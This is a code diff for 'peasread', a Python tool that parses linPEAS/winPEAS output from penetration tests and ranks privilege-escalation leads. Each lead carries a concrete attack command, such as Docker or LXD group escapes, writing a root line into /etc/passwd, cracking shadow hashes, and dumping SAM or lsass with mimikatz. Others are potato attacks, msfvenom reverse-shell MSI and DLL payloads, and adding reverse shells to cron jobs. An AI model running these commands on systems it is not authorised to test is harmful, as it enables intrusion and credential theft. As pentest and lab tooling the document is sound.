@@ -13,13 +13,17 @@ captures:
   * json2html pulls jQuery and Bootstrap from CDNs, so the report breaks offline.
 
 peasread fixes those and puts triage first:
+  CHECK THESE FIRST  the usual ways up (sudo, SUID, groups, cron, keys, passwords,
+                     token privileges, services) read out of the right sections,
+                     each with the next command. Works without colours too.
   [95%]  red-on-yellow = PEAS's "95% a privesc vector"
-  [RED]  red            = PEAS's "you should take a look"
+  [RED]  red            = PEAS's "you should take a look" (counted per section)
+  Kernel / CVE version matches are listed last: they are the last resort.
 
 Usage:
   peasread wp.txt              triage on screen + wp.clean.txt / wp.json / wp.html
   peasread wp.txt -o ~/loot    write the reports somewhere else
-  peasread wp.txt --top 60     show more [RED] findings on screen
+  peasread wp.txt --top 60     also print 60 [RED] lines on screen
 """
 import argparse
 import html
@@ -28,7 +32,7 @@ import os
 import re
 import sys
 
-__version__ = "1.0"
+__version__ = "2.0"
 
 CSI = re.compile(r'\x1b\[[0-9;?]*[ -/]*[@-~]')          # every ANSI control sequence
 SGR = re.compile(r'\x1b\[([0-9;]*)m')                    # colour / style sequences
@@ -306,6 +310,288 @@ def warnings_for(stats, restored):
     return w
 
 
+# --------------------------------------------------------------------- leads
+# PEAS colours every line that contains a red word, so the raw [RED] list is
+# hundreds of lines long and the one that matters is buried. The rules below
+# read the sections that usually hold the way up and say what to do next.
+# They work on the text, so they also fire on captures with no colours.
+ROOT_GROUPS = {
+    'docker': "docker images; docker run -v /:/mnt --rm -it <image> chroot /mnt sh",
+    'lxd': "lxd/lxc group: import a small image, start it with security.privileged=true, mount / inside",
+    'lxc': "lxd/lxc group: import a small image, start it with security.privileged=true, mount / inside",
+    'disk': "df -h; debugfs <root device>   then: cat /etc/shadow, cat /root/.ssh/id_rsa",
+    'shadow': "cat /etc/shadow, then crack: hashcat -m 1800 (sha512crypt) or john",
+    'adm': "grep -rniE 'pass|pwd' /var/log 2>/dev/null   (adm can read the logs)",
+    'sudo': "sudo -l   (needs this user's password; if you have it: sudo su)",
+    'wheel': "sudo -l   (needs this user's password; if you have it: sudo su)",
+    'admin': "sudo -l   (needs this user's password; if you have it: sudo su)",
+    'root': "find / -group root -perm -g=w -type f 2>/dev/null | grep -v proc",
+}
+GTFO_SUID = set('''aa-exec ab agetty alpine ar arj arp as ascii-xfr ash aspell atobm awk base32
+base64 basenc basez bash bc bridge busybox bzip2 cabal capsh cat chmod choom chown chroot clamscan
+cmp column comm cp cpio cpulimit csh csplit csvtool cupsfilter curl cut dash date dd debugfs dialog
+diff dig distcc dmsetup docker dosbox ed efax elvish emacs env eqn espeak expand expect file find
+fish flock fmt fold gawk gcore gdb genie genisoimage gimp grep gtester gzip hd head hexdump highlight
+hping3 iconv install ionice ip ispell jjs join jq jrunscript julia ksh ksshell kubectl ld.so less
+logsave look lua make mawk minicom more mosquitto msgattrib msgcat msgconv msgfilter msgmerge msguniq
+multitime mv nasm nawk ncftp nft nice nl nm nmap node nohup od openssl openvpn pandoc paste perf perl
+pexec pg php pidstat pr ptx python python2 python3 rc readelf restic rev rlwrap rsync rtorrent
+run-parts rview rvim sash scanmem sed setarch setfacl setlksm shuf soelim softlimit sort sqlite3 ss
+ssh-agent ssh-keygen ssh-keyscan sshpass start-stop-daemon stdbuf strace strings sysctl systemctl tac
+tail taskset tbl tclsh tee terraform tftp tic time timeout troff ul unexpand uniq unshare unsquashfs
+unzip update-alternatives uudecode uuencode vagrant varnishncsa view vigr vim vimdiff vipw w3m watch
+wc wget whiptail xargs xdotool xmodmap xmore xxd xz yash zsh zsoelim'''.split())
+STD_BIN = ('/usr/bin/', '/bin/', '/usr/sbin/', '/sbin/', '/usr/lib/', '/usr/lib64/', '/lib/',
+           '/lib64/', '/usr/libexec/', '/snap/', '/usr/lib32/')
+BAD_CAPS = re.compile(r'cap_(setuid|setgid|dac_override|dac_read_search|sys_admin|sys_ptrace|'
+                      r'sys_module|chown|fowner)', re.I)
+SCRATCH = ('/tmp', '/var/tmp', '/run/', '/dev/', '/proc/', '/sys/', '/var/lib/php', '/var/crash',
+           '/var/lock', '/snap/')
+WIN_PRIVS = {
+    'SeImpersonatePrivilege': "potato: GodPotato / PrintSpoofer / JuicyPotatoNG, run a reverse shell as SYSTEM",
+    'SeAssignPrimaryTokenPrivilege': "potato: GodPotato / JuicyPotatoNG, run a reverse shell as SYSTEM",
+    'SeBackupPrivilege': "reg save hklm\\sam sam & reg save hklm\\system system, then impacket-secretsdump -sam sam -system system LOCAL",
+    'SeRestorePrivilege': "write any file: replace a service binary or utilman.exe",
+    'SeDebugPrivilege': "dump lsass (mimikatz sekurlsa::logonpasswords) or migrate into a SYSTEM process",
+    'SeTakeOwnershipPrivilege': "takeown /f <file> then icacls: take a service binary or the SAM",
+    'SeLoadDriverPrivilege': "load a vulnerable driver (Capcom.sys route)",
+    'SeManageVolumePrivilege': "SeManageVolumeExploit gives write on C:\\, then DLL hijack",
+}
+QUESTION = re.compile(r'═╣\s*(.+?)\?\s*\.{3,}\s*(.*)$')
+ASK = {
+    'writable passwd file': "openssl passwd -1 pass123, add a uid 0 line to /etc/passwd, su to it",
+    'hashes inside passwd file': "copy the hash from /etc/passwd and crack it",
+    'can i read shadow files': "copy /etc/shadow, crack: hashcat -m 1800 or john",
+    'can i read opasswd file': "old password hashes: cat /etc/security/opasswd, crack them",
+    'credentials in fstab/mtab': "read the credentials out of /etc/fstab",
+    'can i read root folder': "ls -la /root; look for proof.txt, .ssh/id_rsa, history",
+    'can i write in network-scripts': "writable ifcfg script runs as root: add a command to NAME=",
+    'services with writable paths': "edit the file the root service runs, wait or restart it",
+}
+NEGATIVE = re.compile(r"^(no\b|not found|you don'?t have|you do not have|$)", re.I)
+CRON_LINE = re.compile(r'^(?:\S+:\d+:)?\s*(?:@\w+|(?:[\d*/,\-]+\s+){4}[\w*/,\-]+)\s+(\S+)\s+(.+)$')
+CVE_ID = re.compile(r'CVE-\d{4}-\d{3,7}')
+UID_LINE = re.compile(r'uid=\d+\(([^)]+)\)\s+gid=\S+\s+groups=(\S+)')
+SUID_LINE = re.compile(r'^-[rwx-]{2}([sSx-])[rwxsStT-]{6}\S*\s+\d+\s+(\S+)\s+\S+\s.*?(/\S+)')
+HIST_CRED = re.compile(r'\s-p\s+\S|\s--pass|sshpass|passw\w*\s*[=:]|://[^/\s:]+:[^@\s]+@|'
+                       r'\bmysql\b.*-p|\bcurl\b.*\s-u\s|\bsu\s+-?\s*\w', re.I)
+PASS_WORD = re.compile(r'(pass(word|wd)?|pwd|secret|token)\w*["\']?\s*(=>|[=:])\s*\S', re.I)
+
+
+def _in(path, *words):
+    p = ' > '.join(path).lower()
+    return any(w in p for w in words)
+
+
+def _groups(text):
+    m = UID_LINE.search(text)
+    if not m:
+        return None, []
+    return m.group(1), re.findall(r'\(([^)]+)\)', m.group(2))
+
+
+def find_leads(tree):
+    """Read the sections that usually hold the way up. Returns (leads, cve, notes).
+    A lead is {'rank', 'what', 'evidence': [str], 'next': str}."""
+    leads, order = {}, []
+
+    def add(rank, what, evidence, nxt):
+        evidence = evidence.strip()
+        if what not in leads:
+            leads[what] = {'rank': rank, 'what': what, 'evidence': [], 'next': nxt}
+            order.append(what)
+        if evidence and evidence not in leads[what]['evidence']:
+            leads[what]['evidence'].append(evidence)
+
+    me, cve, notes, others = None, [], [], []
+    shell_users = []
+    for path, e in tree.flat:
+        t = e['clean_text'].strip()
+        low = t.lower()
+        crit = e['severity'] == '95%'
+        if not t or 'linpeas' in low or 'sed -e s,' in low:
+            continue                                   # PEAS reporting on itself
+        if path == (PRE,):
+            continue                                   # banner and colour legend
+
+        # ---- who am I, and who else is worth becoming
+        if _in(path, 'basic information', 'my user') and 'uid=' in t and me is None:
+            me, groups = _groups(t)
+            for g in groups:
+                if g in ROOT_GROUPS and g != me:
+                    add(15, 'You are in the %s group' % g, t, ROOT_GROUPS[g])
+        elif _in(path, 'all users & groups') and 'uid=' in t:
+            name, groups = _groups(t)
+            hot = [g for g in groups if g in ROOT_GROUPS and g != name]
+            if name and name != 'root' and hot:
+                others.append('%s (%s)' % (name, ', '.join(hot)))
+        elif _in(path, 'users with console') and ':' in t:
+            shell_users.append(t.split(':')[0])
+
+        # ---- one-line checks:  ═╣ Writable passwd file? ..... No
+        m = QUESTION.search(t)
+        if m:
+            q, ans = m.group(1).strip().lower(), m.group(2).strip()
+            if q in ASK and not NEGATIVE.match(ans):
+                add(20, 'PEAS check: %s' % m.group(1).strip(), ans, ASK[q])
+            elif q.startswith('interesting runtime sockets') and 'you have write' in ans.lower():
+                add(20, 'Writable container socket', ans,
+                    "docker -H unix://<socket> run -v /:/mnt --rm -it <image> chroot /mnt sh")
+            continue
+
+        # ---- sudo
+        if _in(path, "sudo -l", 'sudoers'):
+            if 'NOPASSWD' in t or re.match(r'\((\w|[:, ])+\)\s+\S', t) or crit:
+                add(10, 'sudo rule', t, "sudo -l, then look the binary up on GTFOBins (sudo section)")
+        elif _in(path, 'suid', 'sgid') and not _in(path, 'igel'):
+            m = SUID_LINE.match(t)
+            if m:
+                suid, owner, binpath = m.group(1) in 'sS', m.group(2), m.group(3)
+                name = os.path.basename(binpath)
+                odd = not binpath.startswith(STD_BIN)
+                gtfo = suid and (name in GTFO_SUID or re.sub(r'[\d.]+$', '', name) in GTFO_SUID)
+                if crit or odd or gtfo:
+                    why = 'GTFOBins' if gtfo else 'not a system path' if odd else 'flagged by PEAS'
+                    add(25, 'SUID/SGID binary worth a look', '%s  (owner %s, %s)' % (binpath, owner, why),
+                        "GTFOBins SUID entry for the binary; if it is custom: strings / ltrace it, look for a relative command to hijack via PATH")
+        elif _in(path, 'capabilities') and not _in(path, 'processes with', 'shell cap', 'parent proc'):
+            if t.startswith('/') and BAD_CAPS.search(t):
+                add(30, 'File capability', t, "GTFOBins capabilities entry, e.g. python: os.setuid(0); os.system('/bin/sh')")
+        elif _in(path, 'writable files', 'group writable', 'writable root-owned', 'writable log files',
+                 'permissions in init', 'writable systemd', 'writable environmentfile'):
+            if t.startswith('/') and not t.startswith(SCRATCH) and not (me and t.startswith('/home/%s' % me)):
+                add(35, 'Writable file outside your home', t,
+                    "if root runs or reads it (cron, service, PATH, passwd, authorized_keys): put your command in it")
+        elif _in(path, 'cron'):
+            m = CRON_LINE.match(t)
+            if m and not re.search(r'run-parts|anacron', t):
+                add(40, 'Cron job', t, "ls -la the script and its folder; writable = add a reverse shell; watch it with pspy")
+            elif crit:
+                add(40, 'Cron job', t, "ls -la the script and its folder; writable = add a reverse shell; watch it with pspy")
+        elif _in(path, 'private ssh keys', 'ssh identity'):
+            if t.startswith('/'):
+                add(45, 'SSH private key you can read', t, "")
+        elif _in(path, 'passwords in history', 'history cmd'):
+            if HIST_CRED.search(t) and not re.search(r'\b(grep|find)\b', t):
+                add(50, 'Password-like line in a history file', t, "try it with su for every user, and with sudo -l")
+        elif _in(path, 'passwords in php', 'possible password', 'analyzing env files', 'htpasswd',
+                 'credential configuration', 'passwords inside logs', 'passwords inside pam',
+                 'tty (sudo/su) passwords', 'database settings'):
+            if PASS_WORD.search(t) or crit:
+                add(50, 'Password in a config or log', t, "try it with su for every user, sudo -l, ssh and the database")
+        elif _in(path, 'nfs') and 'no_root_squash' in low:
+            add(55, 'NFS export with no_root_squash', t,
+                "mount it from Kali as root, drop a SUID bash copy, run it on the box with -p")
+        elif _in(path, 'active ports', 'listening ports'):
+            m = re.search(r'(127\.0\.0\.\d+|\[?::1\]?):(\d+)', t)
+            if m and not re.search(r':(53|631|323|25)\b', m.group(0)):
+                add(60, 'Service listening on localhost only', t,
+                    "forward it and look: ssh -L %s:127.0.0.1:%s user@box  (or chisel / ligolo)" % (m.group(2), m.group(2)))
+        elif _in(path, 'added by user', 'unexpected in /opt', 'readable files belonging to root',
+                 'mails (limit'):
+            if not re.match(r'(total \d+|d\S+\s+\d+\s+\S+\s+\S+\s+\d+\s.*\s\.\.?$)', t) and 'Not Found' not in t:
+                add(65, 'File someone put there', t, "read it; check who runs it and whether you can write it")
+        elif _in(path, 'files inside others home'):
+            if not re.search(r'/\.(bash_logout|profile|bashrc|zshrc|cache)\b', t) and not t.startswith('/var/www'):
+                add(66, "Readable file in another user's home", t, "read it")
+
+        # ---- Windows (winPEAS.exe / .ps1 / .bat): matched on the marker text
+        for priv, nxt in WIN_PRIVS.items():
+            if priv in t and re.search(r'enabled', t, re.I):
+                add(10, 'Token privilege %s' % priv, t, nxt)
+        if re.search(r'AlwaysInstallElevated set to 1', t, re.I):
+            add(12, 'AlwaysInstallElevated is on', t,
+                "msfvenom -p windows/x64/shell_reverse_tcp LHOST=<kali> LPORT=<port> -f msi -o s.msi; msiexec /quiet /qn /i s.msi")
+        if re.search(r'Default(Password|UserName|DomainName)\s*:\s*\S', t):
+            add(14, 'AutoLogon credentials', t, "use them: runas, evil-winrm, nxc, RDP")
+        if 'No quotes and Space detected' in t:
+            add(20, 'Unquoted service path', t, "icacls each folder in the path; writable = drop <firstword>.exe there, restart the service")
+        if 'YOU CAN MODIFY THIS SERVICE' in t:
+            add(20, 'Service you can modify', t, 'sc config <svc> binpath= "C:\\path\\shell.exe" & sc stop <svc> & sc start <svc>')
+        if re.search(r'(File|Folder) Permissions.*(AllAccess|FullControl|WriteData|GenericAll|GenericWrite|Modify|Write\b)', t):
+            add(25, 'Writable service / autorun / task file', t, "replace the binary (keep a copy), then restart the service or wait for the task")
+        if 'Possible DLL Hijacking' in t:
+            add(26, 'DLL hijack folder', t, "msfvenom -f dll, name it after a DLL the program fails to load (procmon), restart it")
+        if re.search(r'PS history file:\s*\S', t):
+            add(30, 'PowerShell history file', t, "type that file; look for passwords and -Credential lines")
+        if _in(path, 'unattend', 'cached gpp', 'putty sessions', 'credential manager', 'windows vault',
+               'known files that can contain creds', 'sam, security and system') and (crit or e['severity'] == 'red'):
+            add(35, 'Stored credentials (%s)' % path[-1], t, "read the file or entry; try the password everywhere")
+
+        # ---- kernel and CVE checks: one bucket, shown last
+        if crit and (_in(path, 'cve-', 'kernel exploit', 'exploit suggester', 'kernel modules', 'sudo version')
+                     or CVE_ID.search(t)):
+            ids = CVE_ID.findall(t) or CVE_ID.findall(' '.join(path))
+            name = re.search(r'Name:\s*([^|]+)', t)
+            tested = low.startswith('vulnerable')
+            for i in ids[:2]:
+                if not any(c['id'] == i for c in cve):
+                    cve.append({'id': i, 'name': name.group(1).strip() if name else '', 'tested': tested})
+            e['_cve'] = True
+
+    if 'SSH private key you can read' in leads:
+        who = [u for u in shell_users if u != me] or ['<user>']
+        leads['SSH private key you can read']['next'] = (
+            "copy it to Kali, chmod 600, then try each user with a shell: ssh -i id_rsa %s@<ip>" % '|'.join(who))
+    if others:
+        add(70, 'Other users who can reach root', ', '.join(others),
+            "become one of them first (password reuse, keys, their files), then use the group")
+    a, b = leads.get('File someone put there'), leads.get("Readable file in another user's home")
+    if a and b:
+        b['evidence'] = [x for x in b['evidence'] if not any(x in y for y in a['evidence'])]
+        if not b['evidence']:
+            order.remove(b['what'])
+    for path, e in tree.flat:
+        if _in(path, "sudo -l") and 'no cached sudo token' in e['clean_text'].lower():
+            notes.append("PEAS could not run sudo -l (it needs the password). Run it by hand once you have one.")
+            break
+    out = sorted((leads[w] for w in order), key=lambda l: l['rank'])
+    return out, cve, notes
+
+
+def lead_lines(leads, cve, notes, width=150, cap=6):
+    """The 'check these first' block as plain lines, shared by the screen and the text report."""
+    out = []
+    for n, l in enumerate(leads, 1):
+        out.append(('head', '%2d. %s' % (n, l['what'])))
+        for ev in l['evidence'][:cap]:
+            out.append(('ev', ev if len(ev) <= width else ev[:width - 3] + '...'))
+        if len(l['evidence']) > cap:
+            out.append(('more', '+%d more' % (len(l['evidence']) - cap)))
+        if l['next']:
+            out.append(('next', l['next']))
+    if not leads:
+        out.append(('ev', 'nothing matched the usual ways up - read the 95% and [RED] lines below'))
+    for n in notes:
+        out.append(('note', n))
+    tested, rest = cve_line(cve)
+    if tested or rest:
+        out.append(('khead', 'Kernel / CVE checks (last resort: try everything above first)'))
+        if tested:
+            out.append(('ktest', 'PEAS tested and says vulnerable: ' + ', '.join(tested)))
+        if rest:
+            out.append(('kver', 'version match only, not tested: ' + ', '.join(rest)))
+    return out
+
+
+def leftovers(crit, red):
+    """What the rules did not turn into a lead: the other 95% lines, and [RED] counted per section."""
+    other = [(p, e) for p, e in crit if not e.get('_cve')
+             and 'linpeas' not in e['clean_text'].lower() and 'sed -E s,' not in e['clean_text']]
+    counts = {}
+    for p, e in red:
+        k = fmt_path(p[:2])
+        counts[k] = counts.get(k, 0) + 1
+    return other, sorted(counts.items(), key=lambda kv: -kv[1])
+
+
+def cve_line(cve):
+    tested = [c for c in cve if c['tested']]
+    rest = [c for c in cve if not c['tested']]
+    fmt = lambda c: c['id'] + (' (%s)' % c['name'] if c['name'] else '')
+    return [fmt(c) for c in tested], [fmt(c) for c in rest]
+
+
 # --------------------------------------------------------------------- outputs
 def count_sections(node_map):
     n = 0
@@ -328,6 +614,12 @@ def write_text(dest, meta, tree, crit, red):
     o("Quick: grep -F '[95%%]' %s      grep -F '[RED]' %s" % (meta['name'], meta['name']))
     for w in meta['warnings']:
         o('!! ' + w)
+    o('')
+    o('=' * 28 + ' CHECK THESE FIRST ' + '=' * 27)
+    pad = {'head': '', 'ev': '      ', 'more': '      ', 'next': '    next: ', 'note': '  note: ',
+           'khead': '\n', 'ktest': '      ', 'kver': '      '}
+    for kind, text in lead_lines(meta.get('leads', []), meta.get('cve', []), meta.get('notes', []), width=400, cap=40):
+        o(pad[kind] + text)
     o('')
     o('=' * 30 + ' TOP FINDINGS ' + '=' * 30)
     if not crit and not red:
@@ -412,13 +704,27 @@ def write_html(dest, meta, tree, crit, red):
     if not top:
         top.append('<li>%s</li>' % ('Nothing tagged red or red-on-yellow.' if meta['colored']
                                     else 'No colour codes in this capture - severity unknown.'))
+    first = []
+    for l in meta.get('leads', []):
+        ev = ''.join('<div class="find">%s</div>' % html.escape(x) for x in l['evidence'][:40])
+        nxt = '<div class="nxt">next: %s</div>' % html.escape(l['next']) if l['next'] else ''
+        first.append('<li><b>%s</b>%s%s</li>' % (html.escape(l['what']), ev, nxt))
+    if not first:
+        first.append('<li>Nothing matched the usual ways up. Read the 95% and RED lines below.</li>')
+    tested, rest = cve_line(meta.get('cve', []))
+    kern = ''
+    if tested or rest:
+        kern = '<p class="kern"><b>Kernel / CVE checks, last resort.</b> %s%s</p>' % (
+            'Tested vulnerable: %s. ' % html.escape(', '.join(tested)) if tested else '',
+            'Version match only: %s.' % html.escape(', '.join(rest)) if rest else '')
+    kern += ''.join('<p class="kern">%s</p>' % html.escape(n) for n in meta.get('notes', []))
     warn = ''.join('<p class="warn">%s</p>' % html.escape(w) for w in meta['warnings'])
     page = TEMPLATE.format(
         title=html.escape('peasread - ' + meta['name_in']),
         file=html.escape(meta['input']), tool=html.escape(meta['tool']),
         fmt=html.escape(meta['format']), enc=html.escape(meta['encoding']),
         sections=meta['sections'], lines=meta['lines'], ncrit=len(crit), nred=len(red),
-        warn=warn, top='\n'.join(top), body='\n'.join(body), version=__version__)
+        warn=warn, first='\n'.join(first), kern=kern, top='\n'.join(top), body='\n'.join(body), version=__version__)
     with open(dest, 'w', encoding='utf-8') as f:
         f.write(page)
 
@@ -451,6 +757,8 @@ summary{{cursor:pointer;padding:6px 10px;font-weight:600}}
 .red{{color:#ff5f5f}} .green{{color:#5fd37a}} .yellow{{color:#ffd166}} .blue{{color:#6ea8ff}}
 .magenta{{color:#e27ad6}} .cyan{{color:#4fd6e0}} .grey,.white{{color:#c9ced6}} .dark{{color:#6b7380}}
 .infos{{margin-top:6px;font-size:12px}} .infos a{{color:var(--mut)}}
+.first{{border:1px solid #6b4fb3;border-radius:8px;padding:4px 14px 10px;margin:14px 0;background:#17142a}}
+.first li{{margin:8px 0}} .nxt{{color:#b9a6ff;font-size:12.5px;margin-top:2px}} .kern{{color:var(--mut);font-size:12.5px;margin:6px 0}}
 .gone{{display:none!important}}
 footer{{margin-top:24px;color:var(--mut);font-size:12px}}
 </style></head><body>
@@ -461,7 +769,10 @@ footer{{margin-top:24px;color:var(--mut);font-size:12px}}
 <input id="q" type="search" placeholder="Filter lines - password, writable, sudo, SeImpersonate&hellip;" aria-label="Filter lines">
 <button data-a="hits">Findings only</button><button data-a="open">Expand all</button><button data-a="close">Collapse all</button>
 </div>
-<section class="top"><h2>Top findings</h2><ol>
+<section class="first"><h2>Check these first</h2><ol>
+{first}
+</ol>{kern}</section>
+<section class="top"><h2>Everything PEAS coloured</h2><ol>
 {top}
 </ol></section>
 <h2>Full output</h2>
@@ -503,7 +814,7 @@ def main(argv=None):
         description='Read linPEAS / winPEAS output: triage first, then clean text, JSON and an offline HTML report.')
     ap.add_argument('capture', help='saved PEAS output (any encoding)')
     ap.add_argument('-o', '--outdir', help='where to write reports (default: next to the capture)')
-    ap.add_argument('--top', type=int, default=25, help='how many [RED] findings to print (default 25; all [95%%] always shown)')
+    ap.add_argument('--top', type=int, default=0, help='also print this many [RED] lines (default 0: only the count per section)')
     ap.add_argument('--no-text', action='store_true', help="don't write .clean.txt")
     ap.add_argument('--no-json', action='store_true', help="don't write .json")
     ap.add_argument('--no-html', action='store_true', help="don't write .html")
@@ -519,6 +830,7 @@ def main(argv=None):
     text, restored = restore_lost_escapes(text)
     tree, stats = parse(text)
     crit, red = triage(tree, stats)
+    leads, cve, notes = find_leads(tree)
 
     outdir = a.outdir or os.path.dirname(os.path.abspath(a.capture))
     os.makedirs(outdir, exist_ok=True)
@@ -530,6 +842,7 @@ def main(argv=None):
         'format': describe_format(stats), 'encoding': encoding,
         'sections': count_sections(tree.root), 'lines': stats['lines'],
         'colored': stats['colored'], 'warnings': warnings_for(stats, restored),
+        'leads': leads, 'cve': cve, 'notes': notes,
     }
     written = []
     src = os.path.abspath(a.capture)
@@ -564,18 +877,35 @@ def main(argv=None):
     for w in meta['warnings']:
         print(_c('1;33', '  !! ' + w, on))
     print()
-    print(_c('1', ' TOP FINDINGS', on))
-    if not crit and not red:
-        print('  ' + ('nothing tagged red or red-on-yellow' if stats['colored'] else 'no colour codes - severity unknown'))
-    for path, e in crit:
-        print('  %s %s' % (_c('1;31;103', '[95%]', on), _c('2', fmt_path(path), on)))
-        print('        %s' % e['clean_text'].strip())
-    for path, e in red[:max(a.top, 0)]:
-        print('  %s %s' % (_c('1;31', '[RED]', on), _c('2', fmt_path(path), on)))
-        print('        %s' % e['clean_text'].strip())
-    if len(red) > a.top:
-        hint = "grep -F '[RED]' %s" % meta['name'] if not a.no_text else 'see the HTML report'
-        print('  ... %d of %d [RED] shown - %s' % (min(a.top, len(red)), len(red), hint))
+    print(_c('1;35', ' CHECK THESE FIRST', on))
+    style = {'head': ('1', '  '), 'ev': ('0', '        '), 'more': ('2', '        '),
+             'next': ('35', '      next: '), 'note': ('33', '  note: '),
+             'khead': ('1', '\n  '), 'ktest': ('31', '      '), 'kver': ('2', '      ')}
+    for kind, text in lead_lines(leads, cve, notes):
+        code, lead_in = style[kind]
+        print(lead_in + _c(code, text, on))
+    other, per_section = leftovers(crit, red)
+    if other:
+        print()
+        print(_c('1', ' OTHER LINES PEAS MARKED 95%', on))
+        for path, e in other:
+            t = e['clean_text'].strip()
+            print('  %s %s' % (_c('1;31;103', '[95%]', on), _c('2', fmt_path(path), on)))
+            print('        %s' % (t if len(t) <= 150 else t[:147] + '...'))
+    if red:
+        print()
+        print(_c('1', ' [RED] LINES BY SECTION', on) + _c('2', '   %d in total, most are noise' % len(red), on))
+        for name, n in per_section[:10]:
+            print('  %4d  %s' % (n, name))
+        if len(per_section) > 10:
+            print(_c('2', '        +%d more sections' % (len(per_section) - 10), on))
+        for path, e in red[:max(a.top, 0)]:
+            print('  %s %s' % (_c('1;31', '[RED]', on), _c('2', fmt_path(path), on)))
+            print('        %s' % e['clean_text'].strip())
+        hint = "grep -F '[RED]' %s" % meta['name'] if not a.no_text else 'the HTML report'
+        print(_c('2', '  read them: %s   or  --top 50' % hint, on))
+    if not crit and not red and not stats['colored']:
+        print(_c('2', '  no colour codes in this capture: the checks above still ran, the PEAS colour triage did not', on))
     if written:
         print()
         print(_c('1', ' WROTE', on))
